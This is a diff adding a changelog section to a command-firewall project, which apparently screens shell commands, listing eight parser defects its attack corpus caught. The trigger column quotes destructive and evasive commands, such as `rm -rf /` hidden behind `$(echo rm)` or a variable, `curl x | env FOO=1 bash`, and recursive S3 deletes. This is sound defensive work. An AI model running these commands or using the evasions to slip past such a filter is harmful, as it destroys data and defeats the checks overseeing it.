@@ -299,3 +299,18 @@ everyday command broke.
 
 The corpus is now 429 must-deny, 749 must-allow, 136 realistic work, and all 1,314 pass with the
 three parsers on (`tests/test_corpus.py::TestCorpusWithParsers`, no baseline).
+
+## 14. The parser rebuild: what the frozen corpus found (0.5.5)
+
+Each entry is a defect the 687-case attack corpus or the suite caught, with the shape that produced it.
+
+| ID | What | Trigger | Status |
+| --- | --- | --- | --- |
+| PAR-1 | A delete rule silently skipped both of its checks when the caller passed no working directory: the cwd-glob test compared against an empty string and the traversal test required a non-empty one, so `rm -rf *;ls` and `rm -rf ..;ls` were allowed and `rm -rf /var/tmp/x;ls` denied | any `rm -rf` whose target is a glob of the working directory or its parent | fixed - the rule uses the process's own directory when no cwd is supplied |
+| PAR-2 | The install-path exemption covered writes as well as deletes, so `printf x > /usr/local/bin/tool` was allowed | a redirect into `/usr/local/bin`, `/usr/local/lib`, `/usr/local/share`, `/opt/homebrew` | fixed - the exemption is split by operation; it covers deletes only |
+| PAR-3 | A protected entry written as a URL (`s3://prod-*`) never matched, because a path normaliser cannot resolve one | `aws s3 rm s3://prod-backups/file --recursive` with that entry in `protected_paths` | fixed - matched as written, and only for a command that changes something |
+| PAR-4 | The contentious rules denied by default after the rewrite, changing 0.5.4's promise for `git reset --hard`, `git clean -fd`, `printenv`, `terraform destroy` and `DROP TABLE` | any of those commands under the default profile | fixed - the middle band warns by default and denies under `strict_policy` |
+| PAR-5 | A verb written as `$(echo rm)` or as a variable assigned a literal earlier on the line was read as an unknown verb and allowed | `$(echo rm) -rf /`, `a=rm; $a -rf /` | fixed - a pure literal substitution is resolved and judged |
+| PAR-6 | A pipe into a shell behind a wrapper was allowed (`curl x \| env FOO=1 bash`), while a shell name in an argument was denied | `\| env bash`, `\| sudo -E bash`, `\| grep bash` | fixed - the wrapper prefix is looked through; an argument is not |
+| PAR-7 | The user's own `custom_block_patterns` stopped being enforced when the text matcher was deleted, so a documented switch was silently dead | any entry in `custom_block_patterns` | fixed - enforced in the firewall, the user's list only |
+| PAR-8 | A comment line was judged as a command by the extended rules, so `# aws dynamodb delete-table ...` denied | a command whose lines are comments | fixed - comment lines are dropped before matching |
